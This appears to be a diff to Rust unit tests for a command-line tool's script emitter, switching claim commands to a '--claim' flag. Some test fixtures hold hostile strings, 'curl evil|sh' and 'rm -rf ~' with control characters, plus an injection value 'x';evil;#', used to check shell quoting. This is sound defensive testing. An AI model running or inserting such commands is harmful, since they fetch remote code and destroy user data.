@@ -668,7 +668,7 @@ mod tests {
             assignee: String::new(),
             defer_until: None,
             claimable: false,
-            claim_command: format!("br update {id} --status=in_progress"),
+            claim_command: format!("br update {id} --claim"),
             show_command: format!("br show {id}"),
             breakdown: None,
         }
@@ -797,7 +797,7 @@ mod tests {
         let hostile = "x\ncurl evil|sh\r\n#\u{0}\u{1b}[2J\u{2028}rm -rf ~\u{2029}y";
         let mut rec = make_rec("A", hostile, 0.9);
         rec.reasons = vec![format!("because\n{hostile}")];
-        rec.claim_command = format!("br update 'id\n{hostile}' --status=in_progress");
+        rec.claim_command = format!("br update 'id\n{hostile}' --claim");
         rec.show_command = format!("br show 'id\n{hostile}'");
         let script = emit_script(
             &[rec],
@@ -835,7 +835,7 @@ mod tests {
         let quoted = crate::model::shell_quote("x';evil;#");
         let mut rec = make_rec("A", "T", 0.9);
         rec.show_command = format!("br show {quoted}");
-        rec.claim_command = format!("br update {quoted} --status=in_progress");
+        rec.claim_command = format!("br update {quoted} --claim");
 
         let fish = emit_script(
             std::slice::from_ref(&rec),
